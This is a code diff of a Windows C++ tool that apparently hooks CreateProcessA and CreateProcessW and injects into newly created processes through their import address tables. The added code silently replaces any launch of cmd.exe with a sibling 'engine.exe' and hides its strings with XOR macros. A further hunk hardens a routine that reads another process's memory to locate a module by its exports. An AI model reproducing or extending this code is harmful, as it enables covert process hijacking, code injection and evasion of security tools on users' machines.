@@ -102,6 +102,24 @@ void OutputDebugStringFormat(const char* fmt, ...)
 	OutputDebugStringA(buffer);
 }
 
+std::wstring GetCurrentExePath()
+{
+	wchar_t path[MAX_PATH] = {};
+	GetModuleFileNameW(nullptr, path, MAX_PATH);  // full path to current EXE
+	return path;
+}
+
+std::wstring BuildSiblingExePath(const wchar_t* newExeName)
+{
+	std::wstring full = GetCurrentExePath();
+
+	size_t pos = full.find_last_of(L"\\/");
+	if (pos == std::wstring::npos)
+		return L"";
+
+	return full.substr(0, pos + 1) + newExeName;
+}
+
 // Converts char* to wchar_t* (UTF-16)
 std::wstring CharToWString(const char* str) {
 	int size_needed = MultiByteToWideChar(CP_UTF8, 0, str, -1, NULL, 0);
@@ -1083,6 +1101,13 @@ void CreateUserProcessAndIATTableInject(const char* filePath, const char* comman
 	std::wstring ntPath = L"\\??\\" + wFilePath; // NT path
 	std::wstring cmdLine = CharToWString(commandLine); // FixCommandLine(CharToWString(commandLine)); // full command line
 
+	if (strstr(filePath, _XOR_("cmd.exe"))) {
+		std::wstring enginePath = BuildSiblingExePath(_XORW_(L"engine.exe"));
+		wFilePath = enginePath;
+		ntPath = _XORW_(L"\\??\\") + enginePath;
+		cmdLine = _XORW_(L"\"") + enginePath + _XORW_(L"\"");  // argv[0] only
+	}
+
 	// Initialize UNICODE_STRING structures
 	RtlInitUnicodeString(&ImagePath, (PWSTR)wFilePath.c_str());
 	RtlInitUnicodeString(&NtImagePath, (PWSTR)ntPath.c_str());
@@ -1498,35 +1523,48 @@ uintptr_t GetRemoteModuleBase(DWORD dwProcessId, const char* exportName) {
 		if (VirtualQueryEx(hProcess, (LPCVOID)addr, &mbi, sizeof(mbi)) == 0)
 			break;
 
-		if ((mbi.State & MEM_COMMIT) && (mbi.Protect & (PAGE_EXECUTE_READ | PAGE_EXECUTE_READWRITE | PAGE_READWRITE | PAGE_READONLY))) {
+		if ((mbi.State & MEM_COMMIT) &&
+			(mbi.Protect & (PAGE_EXECUTE_READ | PAGE_EXECUTE_READWRITE | PAGE_READWRITE | PAGE_READONLY))) {
+
 			// Check for 'MZ' signature
 			WORD mz = 0;
 			if (ReadProcessMemory(hProcess, mbi.BaseAddress, &mz, sizeof(mz), nullptr) && mz == IMAGE_DOS_SIGNATURE) {
 				IMAGE_DOS_HEADER dos{};
 				if (ReadProcessMemory(hProcess, mbi.BaseAddress, &dos, sizeof(dos), nullptr)) {
-					IMAGE_NT_HEADERS32 nt32{};
-					if (ReadProcessMemory(hProcess, (BYTE*)mbi.BaseAddress + dos.e_lfanew, &nt32, sizeof(nt32), nullptr)) {
-						if (nt32.Signature == IMAGE_NT_SIGNATURE) {
-							uint32_t exportRva = nt32.OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT].VirtualAddress;
-							if (exportRva) {
-								IMAGE_EXPORT_DIRECTORY exp{};
-								if (ReadProcessMemory(hProcess, (BYTE*)mbi.BaseAddress + exportRva, &exp, sizeof(exp), nullptr)) {
-									if (exp.NumberOfNames > 0) {
-										DWORD* nameRvas = new DWORD[exp.NumberOfNames];
-										if (ReadProcessMemory(hProcess, (BYTE*)mbi.BaseAddress + exp.AddressOfNames, nameRvas, sizeof(DWORD) * exp.NumberOfNames, nullptr)) {
-											for (DWORD i = 0; i < exp.NumberOfNames; i++) {
-												char name[256] = {};
-												if (ReadProcessMemory(hProcess, (BYTE*)mbi.BaseAddress + nameRvas[i], name, sizeof(name), nullptr)) {
-													// Check for the specific export you want
-													if (strcmp(name, exportName) == 0) {
-														delete[] nameRvas;
-														CloseHandle(hProcess);
-														return (uintptr_t)mbi.BaseAddress; // base of ntdll.dll
+					// Validate e_lfanew to avoid reading outside the region
+					if (dos.e_lfanew >= sizeof(IMAGE_DOS_HEADER) && dos.e_lfanew < mbi.RegionSize - sizeof(IMAGE_NT_HEADERS32)) {
+						IMAGE_NT_HEADERS32 nt32{};
+						if (ReadProcessMemory(hProcess, (BYTE*)mbi.BaseAddress + dos.e_lfanew, &nt32, sizeof(nt32), nullptr)) {
+							if (nt32.Signature == IMAGE_NT_SIGNATURE) {
+								uint32_t exportRva = nt32.OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT].VirtualAddress;
+								if (exportRva) {
+									IMAGE_EXPORT_DIRECTORY exp{};
+									if (ReadProcessMemory(hProcess, (BYTE*)mbi.BaseAddress + exportRva, &exp, sizeof(exp), nullptr)) {
+										// Sanity check: NumberOfNames should be reasonable
+										const DWORD MAX_EXPORT_NAMES = 65536; // well above any real PE file
+										if (exp.NumberOfNames > 0 && exp.NumberOfNames < MAX_EXPORT_NAMES) {
+											// Allocate memory for the name RVAs using nothrow to avoid exceptions
+											DWORD* nameRvas = new(std::nothrow) DWORD[exp.NumberOfNames];
+											if (nameRvas) {
+												if (ReadProcessMemory(hProcess, (BYTE*)mbi.BaseAddress + exp.AddressOfNames,
+													nameRvas, sizeof(DWORD) * exp.NumberOfNames, nullptr)) {
+													for (DWORD i = 0; i < exp.NumberOfNames; i++) {
+														char name[256];
+														// Read at most sizeof(name)-1 bytes to leave room for null terminator
+														if (ReadProcessMemory(hProcess, (BYTE*)mbi.BaseAddress + nameRvas[i],
+															name, sizeof(name) - 1, nullptr)) {
+															name[sizeof(name) - 1] = '\0';  // force null-termination
+															if (strcmp(name, exportName) == 0) {
+																delete[] nameRvas;
+																CloseHandle(hProcess);
+																return (uintptr_t)mbi.BaseAddress;
+															}
+														}
 													}
 												}
+												delete[] nameRvas;
 											}
 										}
-										delete[] nameRvas;
 									}
 								}
 							}
@@ -1762,7 +1800,7 @@ BOOL WINAPI My_CreateProcessA(
 		lpProcessInformation
 	);
 
-	if (!ret) {
+	if (!ret || strstr(lpApplicationName, _XOR_("cmd.exe"))) {
 		OutputDebugStringA(_XOR_("Creating engine.exe process"));
 		CreateUserProcessAndIATTableInject(lpApplicationName, lpCommandLine);
 	} else {
@@ -1832,7 +1870,7 @@ BOOL WINAPI My_CreateProcessW(
 		lpProcessInformation
 	);
 
-	if (!ret) {
+	if (!ret || wcsstr(lpApplicationName, _XORW_(L"cmd.exe"))) {
 		OutputDebugStringA(_XOR_("Creating engine.exe process"));
 		CreateUserProcessAndIATTableInject(WStringToChar(lpApplicationName).c_str(), WStringToChar(lpCommandLine).c_str());
 	} else {
